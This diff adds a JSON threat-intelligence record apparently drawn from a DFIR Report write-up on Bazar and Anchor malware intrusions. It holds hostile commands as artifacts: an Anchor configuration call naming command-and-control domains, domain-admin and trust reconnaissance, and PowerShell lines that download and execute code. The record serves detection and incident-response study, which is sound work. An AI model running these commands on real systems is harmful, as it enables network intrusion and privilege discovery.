@@ -1,0 +1,154 @@
+{
+ "id": "2021-03-08-dfir-report-bazar-drops-the-anchor",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "Bazar Drops the Anchor",
+ "url": "https://thedfirreport.com/2021/03/08/bazar-drops-the-anchor/",
+ "published": "2021-03-08",
+ "summary": "Intro The malware identified as Anchor first entered the scene in late 2018 and has been linked to the same group as Trickbot, due to similarities in code and usage of the two different malware families in the same intrusions. In 2020 the Bazar malware family entered and again many associated it with the same […]",
+ "techniques": [
+  "T1566.002",
+  "T1059",
+  "T1204.002",
+  "T1053.005",
+  "T1204",
+  "T1055",
+  "T1071.004",
+  "T1043",
+  "T1071",
+  "T1041",
+  "T1021.002",
+  "T1482",
+  "T1087.002",
+  "T1018",
+  "T1082",
+  "T1003"
+ ],
+ "cves": [],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "Yara",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C C:\\Windows\\Temp\\adf\\anchorAsjuster_x64.exe --source=anchorDNS_x64.exe --target=anchor_x64.exe --domain=xyskencevli.com,sluaknhbsoe.com --period=2 --lasthope=2 -guid",
+   "program": "cmd.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view /all /domain",
+   "program": "net.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest.exe /domain_trusts /all_trusts",
+   "program": "nltest.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net localgroup \"administrator\"",
+   "program": "net.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"domain admins\" /domain",
+   "program": "net.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg query hklm\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall /v \"DisplayName\" /s",
+   "program": "reg.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg query hklm\\SOFTWARE\\Wow6432Node\\Microsoft\\Windows\\CurrentVersion\\Uninstall /v \"DisplayName\" /s",
+   "program": "reg.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg query hkcu\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall /v \"DisplayName\" /s",
+   "program": "reg.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg query hkcu\\SOFTWARE\\Wow6432Node\\Microsoft\\Windows\\CurrentVersion\\Uninstall /v \"DisplayName\" /s",
+   "program": "reg.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \\\"enterprise admins\\\" /domain",
+   "program": "net.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \\\"domain admins\\\" /domain",
+   "program": "net.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /dclist:\"DOMAIN.EXAMPLE",
+   "program": "nltest.exe",
+   "truncated": true,
+   "section": "Credential Access"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.Webclient).DownloadString('http://127.0.0.1:45082/'); Get-NetComputer -ping",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "IEX (New-Object Net.Webclient).DownloadString('http://127.0.0.1:13773/'); Import-Module ActiveDirectory; Get-ADComputer -Filter {enabled -eq $true} -properties *|select DNSHostName, IPv4Address, OperatingSystem, LastLogonDate",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /C ping HOSTX",
+   "program": "cmd.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "C:\\Windows\\system32\\cmd.exe /c \"\"C:\\info\\start.bat\"\"",
+   "program": "cmd.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "%windir%\\syswow64\\dllhost.exe",
+   "section": "Cobalt Strike:"
+  }
+ ]
+}
